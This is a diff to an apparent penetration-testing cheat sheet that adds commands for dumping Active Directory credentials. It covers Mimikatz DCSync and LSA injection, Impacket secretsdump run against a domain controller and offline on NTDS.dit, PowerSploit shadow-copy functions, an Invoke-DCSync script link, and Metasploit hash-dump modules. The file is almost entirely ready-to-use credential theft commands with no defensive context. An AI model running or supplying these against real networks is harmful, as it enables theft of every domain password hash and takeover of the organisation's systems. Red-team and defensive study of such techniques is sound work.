@@ -41,3 +41,60 @@ quit
 
 `copy \\?\GLOBALROOT\Device\HarddiskVolumeShadowCopy1\windows\system32\config\SYSTEM C:\audit\SYSTEM`
 
+## Mimikatz
+
+`lsadump::dcsync /domain:blah.blah /all /csv`
+
+- Against a specific user:
+
+`lsadump::dcsync /domain:blah.blah /user:test`
+
+- Run the folllowing on the domain controller
+
+```
+privilege::debug
+lsadump::lsa /inject
+```
+
+## Impacket
+
+- With domain admin user:
+
+`secretsdump.py -just-dc-ntlm <domain>/<user>@<domain-controller> -outfile file`
+
+- Drop the -just-dc-ntlm if you also want LSASS secrets 
+
+- Offline mode with NTDS.dit and SYSEM hive
+
+`secretsdump.py -system SYSTEM -ntds NTDS.dit LOCAL`
+
+## Powersploit
+
+https://github.com/PowerShellMafia/PowerSploit/blob/master/Exfiltration/VolumeShadowCopyTools.ps1
+
+```
+Import-Module .\VolumeShadowCopyTools.ps1
+New-VolumeShadowCopy -Volume C:\
+Get-VolumeShadowCopy
+```
+
+## Invoke-DCSync
+
+https://gist.githubusercontent.com/monoxgas/9d238accd969550136db/raw/7806cc26744b6025e8f1daf616bc359cb6a11965/Invoke-DCSync.ps1
+
+`Invoke-DCSync`
+
+`Invoke-DCSync -PWDumpFormat`
+
+## Metasploit
+
+`auxiliary/admin/smb/psexec_ntdsgrab`
+
+`windows/gather/credentials/domain_hashdump`
+
+From inside meterpreter:
+
+`hashdump`
+
+
+
